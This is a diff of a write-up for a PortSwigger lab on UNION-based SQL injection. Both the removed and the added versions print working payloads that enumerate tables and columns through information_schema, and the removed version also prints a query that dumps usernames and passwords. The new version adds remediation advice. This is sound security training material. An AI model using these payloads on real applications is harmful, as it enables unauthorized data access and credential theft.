@@ -1,67 +1,94 @@
-# 📝 Lab: SQL injection attack, listing the database contents on non-Oracle databases
+# Lab 05 — SQL Injection: Listing Database Contents on Non-Oracle Databases
 
-- **Vulnerability:** SQL Injection.
-- **Difficulty:** PRACTITIONER.
-- **Objective:** Log in as the administrator.
+| Field | Details |
+|---|---|
+| Vulnerability | SQL injection |
+| Difficulty | Practitioner |
+| Objective | Identify the relevant user table and retrieve the lab administrator's credentials |
+| Injection point | The <code>category</code> query parameter |
+| Database syntax in this write-up | PostgreSQL-style metadata and concatenation |
 
----
+## Overview
 
-## 🛠️ Tools Used
-- Browser (FoxyProxy)
-- Burp Suite
+This lab demonstrates how a UNION-based SQL injection can query database metadata. Non-Oracle database engines commonly expose metadata through the <code>information_schema</code> views.
 
----
+The exact schema names and case handling vary by database. This write-up uses the PostgreSQL-style <code>public</code> schema shown in the lab workflow.
 
-## 🐾 Steps to Reproduce
-1. Open the lab's main page, turn on the *FoxyProxy* extension, and click on any category (e.g., Pets).
-2. Open **Burp Suite -> Proxy -> HTTP History**, find the request, and press `Ctrl+R` to send it to **Repeater**.
-3. In Repeater, look at the request: `GET /filter?category=Gifts HTTP/2`. The `category` parameter is our vulnerable injection point.
-4. First, we need to find out how many columns the original query uses by injecting an `ORDER BY` payload:
-   `GET /filter?category=Gifts'+ORDER+BY+1-- ` 
-   *(Note: If you get a 500 Internal Server Error, it's a common quirk in PostgreSQL where the database requires a space after the comment syntax. To fix this, just add a URL-encoded space `(--+)` or `(--%20)`).*
-   Keep increasing the number (`ORDER BY 2`, `ORDER BY 3`). When `ORDER BY 3` causes an error, it means the table has exactly **2 columns**.
-5. Next, we test the `UNION` payload and figure out the data types:
-   `GET /filter?category=Gifts'+UNION+SELECT+NULL,NULL--+` (Returns 200 OK).
-   Now, replace `NULL` with a string value like `'a'` to check if the columns accept text:
-   `GET /filter?category=Gifts'+UNION+SELECT+'a','a'--+`
-   Since it returns a **200 OK**, we know both columns can hold string data. Perfect!
-6. Now, let's hunt for the table names. We can dump them using `information_schema.tables`:
-   `GET /filter?category=Gifts'+UNION+SELECT+'a',table_name+FROM+information_schema.tables+WHERE+table_schema='public'--+`
-   *(Tip: We use `table_schema='public'` to filter out default system tables and only show the tables created by the developers).*
-7. Look at the response, and you will find a table named something like `users_XXXX` (the random characters change per session). Next, we need to find the exact column names inside that table:
-   `GET /filter?category=Gifts'+UNION+SELECT+'a',column_name+FROM+information_schema.columns+WHERE+table_name='users_XXXX'--+`
-8. The response will reveal the columns. You'll see `username_XXXX` and `password_XXXX`. Since our `UNION` payload only has room for 2 columns, this is exactly what we need!
-9. Time to dump the credentials. Inject this payload to extract the usernames and passwords:
-   `GET /filter?category=Gifts'+UNION+SELECT+username_XXXX,password_XXXX+FROM+users_XXXX--+`
-10. Check the response in Repeater, scroll down, and grab the administrator's username and password.
-11. Finally, go to the **My account** login page, enter the admin credentials, and boom! The **Lab Solved** banner will appear.
+## Tools
 
-<img width="1917" height="906" alt="Screenshot 2026-09-15 224607" src="https://github.com/user-attachments/assets/6fd2b61f-0f4b-45b7-866e-ea1702642fe6" />
+- Browser with FoxyProxy
+- Burp Suite Community Edition
+- Repeater
 
----
+## Procedure
 
-## 🎯 Impact
-The impact of this vulnerability is critical. An attacker can dump all user credentials stored in the database, including the administrator's. This leads to massive Account Takeovers (ATO), exposure of sensitive personal data, and a complete system compromise.
+1. Open the lab, select a category, and capture the request.
+2. Send the request to Repeater and locate the <code>category</code> parameter.
+3. Determine the original query's column count. This lab uses two columns.
+4. Confirm that a two-column UNION query is accepted.
+5. Test compatible text values to identify the output columns that can display strings.
+6. Query <code>information_schema.tables</code> to identify the lab's user table in the <code>public</code> schema.
+7. Query <code>information_schema.columns</code> to identify the username and password columns.
+8. Use the discovered identifiers in the lab's intended UNION query.
+9. Locate the administrator record and use the lab credentials to complete the assigned login objective.
+10. Confirm completion using the Academy's **Lab Solved** banner.
 
----
+## Lab Payloads
 
-## 💣 Payload
-```sql
--- Finding columns & data types
-'+ORDER+BY+1--+
+Confirm the output shape:
+
+~~~sql
 '+UNION+SELECT+NULL,NULL--+
+~~~
+
+Check text compatibility:
+
+~~~sql
 '+UNION+SELECT+'a','a'--+
+~~~
 
--- Extracting table names
-'+UNION+SELECT+'a',table_name+FROM+information_schema.tables+WHERE+table_schema='public'--+
+List tables in the PostgreSQL <code>public</code> schema:
 
--- Extracting column names (Replace users_XXXX with your target table)
-'+UNION+SELECT+'a',column_name+FROM+information_schema.columns+WHERE+table_name='users_XXXX'--+
+~~~sql
+'+UNION+SELECT+'a',table_name
+FROM+information_schema.tables
+WHERE+table_schema='public'--+
+~~~
 
--- Dumping the data
-'+UNION+SELECT+username_XXXX,password_XXXX+FROM+users_XXXX--+
+List columns in the lab's discovered user table:
 
-```
+~~~sql
+'+UNION+SELECT+'a',column_name
+FROM+information_schema.columns
+WHERE+table_name='users_xxxx'--+
+~~~
 
-## 🔗 Reference:
-For more powerful payloads, check out the [PortSwigger SQLi Cheat Sheet.](https://portswigger.net/web-security/sql-injection/cheat-sheet)
+The final lab query uses the table and column identifiers actually returned by the lab. Replace the illustrative <code>users_xxxx</code> and column names with the values from your own lab instance.
+
+## Why It Works
+
+The <code>information_schema</code> views describe database objects visible to the current database user. A UNION query can display selected metadata when its column count and data types match the original result.
+
+In PostgreSQL, <code>table_schema='public'</code> restricts the table lookup to that schema. Other engines may require a different schema or current-database filter.
+
+## Security Impact
+
+If application input can alter SQL structure, an attacker may be able to enumerate database objects and expose records accessible to the application's database account. The impact depends on the account's permissions and the data returned by the application.
+
+## Root Cause and Remediation
+
+Use parameterized queries for all user-controlled values. Apply least privilege to the database account, restrict access to unnecessary metadata, and do not rely on hiding table names as a security control.
+
+## Evidence
+
+<img width="1917" height="906" alt="PortSwigger lab completion screenshot" src="https://github.com/user-attachments/assets/6fd2b61f-0f4b-45b7-866e-a434faf1025a" />
+
+## Key Takeaways
+
+- Metadata views can reveal table and column names.
+- Schema filters are database-specific.
+- Database permissions determine which metadata and records an application account can access.
+
+## Reference
+
+[PortSwigger SQL injection cheat sheet](https://portswigger.net/web-security/sql-injection/cheat-sheet)
